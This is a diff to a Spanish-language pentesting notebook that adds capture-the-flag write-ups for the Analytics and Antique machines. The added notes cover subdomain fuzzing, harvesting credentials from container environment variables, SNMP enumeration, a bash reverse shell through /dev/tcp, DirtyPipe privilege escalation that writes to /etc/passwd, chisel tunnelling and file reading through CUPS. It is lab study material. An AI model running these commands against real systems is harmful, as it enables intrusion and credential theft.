@@ -46,6 +46,8 @@ máquinas y pasa las notas en crudo; el agente las enriquece y documenta.
    - 6.4 [Sea (HTB) — dashboard root RCE](#64-sea-htb--dashboard-root-rce)
    - 6.5 [FTP anónimo (HTB) — flag desde archivo](#65-ftp-anónimo-htb--flag-desde-archivo)
    - 6.6 [Admirer (HTB) — Adminer + PYTHONPATH hijack → SUID bash](#66-admirer-htb--adminer--pythonpath-hijack--suid-bash)
+   - 6.7 [Analytics (eWPT) — Docker fingerprinting + fuzzing + proxies](#67-analytics-ewpt--docker-fingerprinting--fuzzing--proxies)
+   - 6.8 [Antique (HTB) — SNMP + telnet + DirtyPipe + chisel + CUPS](#68-antique-htb--snmp--telnet--dirtypipe--chisel--cups)
 7. [Windows / Active Directory](#7-windows--active-directory)
    - 7.1 [Enumeración SMB](#71-enumeración-smb-escaneo-de-máquinas-windows)
    - 7.2 [Group Policy Preferences](#72-group-policy-preferences-groupxml--gpp-decrypt)
@@ -1174,6 +1176,118 @@ en `/bin/bash`. Luego:
 ```bash
 bash -p      # shell con SUID -> root
 ```
+
+
+## 6.7 Analytics (eWPT) — Docker fingerprinting + fuzzing + proxies
+
+Máquina **Analytics** (eWPT): técnicas de recon de contenedores, fuzzing de subdominios,
+proxy de Burp en `requests` y captura de tráfico ICMP.
+
+### 6.7.1 Fingerprinting de Docker y fuzzing de subdominios
+- Al sacar el **codename** del SO y los *hits* que devuelve, se puede intuir que se está
+  empleando **Docker** (imágenes base con codename conocido).
+- Fuzzing de subdominios/vhost con `wfuzz` inyectando `Host: FUZZ.<dominio>`:
+
+```bash
+wfuzz -c -t 200 --hw=10 -w <Diccionario secLists> -H "Host: FUZZ.<dominio>" http://<dominio>/
+```
+
+### 6.7.2 Proxy de Burp en peticiones Python
+Para enrutar `requests` por Burp (u otro proxy) se pasa el dict `proxies`:
+
+```python
+burp = {'http': 'http://localhost:8080', 'https': 'http://localhost:8080'}
+request = requests.post(url, json=payload, headers=headers, proxies=burp)
+```
+
+### 6.7.3 Captura de paquetes ICMP con tcpdump
+```bash
+tcpdump -i <interfaz> icmp -n
+# en otra terminal:
+ping -c 1 <ip_destino>
+```
+
+### 6.7.4 Detección de contenedor y recolección de secretos
+- `hostname` y `ip a` revelan si estamos dentro de un contenedor (red 172.x, hostname aleatorio).
+- Dentro del contenedor, `env` lista **todas las variables de entorno** → a menudo
+  contienen usuario/contraseña que luego sirven para un acceso SSH.
+- `uname -a` da el kernel/SO → sobre esa versión se busca la vulnerabilidad o exploit adecuado
+  y se explota la máquina.
+
+---
+
+## 6.8 Antique (HTB) — SNMP + telnet + DirtyPipe + chisel + CUPS
+
+Máquina **Antique**: enumeración SNMP, reversa por telnet/printer, escalada con
+**DirtyPipe (CVE-2022-0847)**, túnel con **chisel** y RCE vía **CUPS**.
+
+### 6.8.1 Escaneo UDP y enumeración SNMP
+```bash
+nmap -sU --top-ports 100 --open -T5 -v -n <ip>
+```
+Si el servicio es **SNMP**:
+```bash
+snmpwalk -c public -v2c <ip>            # comunidad por defecto "public"
+apt install snmp-mibs-downloader
+# editar /etc/snmp/snmp.conf y comentar:  #mibs :
+snmpwalk -c public -v2c <ip> 1          # el "1" da mas info; suele devolver datos hex
+```
+Decodificar la data hexadecimal:
+```bash
+echo "<hexadecimal_data>" | xargs | xxd -ps -r
+```
+
+### 6.8.2 Telnet → reverse shell
+La máquina corre **telnet**; con la contraseña decodificada se conecta. Por la impresora
+se podían ejecutar comandos con `exec`:
+```bash
+exec bash -c 'bash -i >& /dev/tcp/<ip>/<port> 0>&1'
+```
+Del lado del atacante, en escucha:
+```bash
+nc -nlvp 443
+```
+Mejorar la consola (TTY):
+```bash
+which python3
+python -c 'import pty; pty.spawn("/bin/bash")'
+```
+Enumerar puertos y servicios locales:
+```bash
+netstat -nat
+curl http://<ip>:<port>      # comprobar si hay servicio web
+```
+
+### 6.8.3 Escalada con DirtyPipe (CVE-2022-0847)
+```bash
+which gcc                                          # comprobar compilador
+# clonar https://github.com/Arinerron/CVE-2022-0847-DirtyPipe-Exploit
+# en /tmp se crea el script exploit.c
+gcc -o exploit exploit.c
+./exploit
+# inyecta un usuario en /etc/passwd con password "aaron"
+cat /etc/passwd   # confirma la inyección; sino revisar con ls -la
+```
+
+### 6.8.4 Túnel con chisel
+```bash
+# clonar repo chisel y compilar:
+go build -ldflags "-s -w" .
+# atacante (server):
+./chisel server --reverse -p 1234
+# máquina remota (client):
+./chisel client <ip>:1234 R:4444:localhost:4444
+```
+Crea un túnel entre cliente y atacante para pivotar servicios internos.
+
+### 6.8.5 RCE vía CUPS (log injection → root)
+```bash
+cupsctl ErrorLog=/etc/passwd
+curl -s -X GET http://<ip>:<port>/admin/log/error_log
+```
+Al apuntar el log de errores a `/etc/passwd` y leerlo vía el endpoint de admin, se logra
+ejecución de comandos de sistema → **acceso a root**.
+
 
 # 7. Windows / Active Directory
 
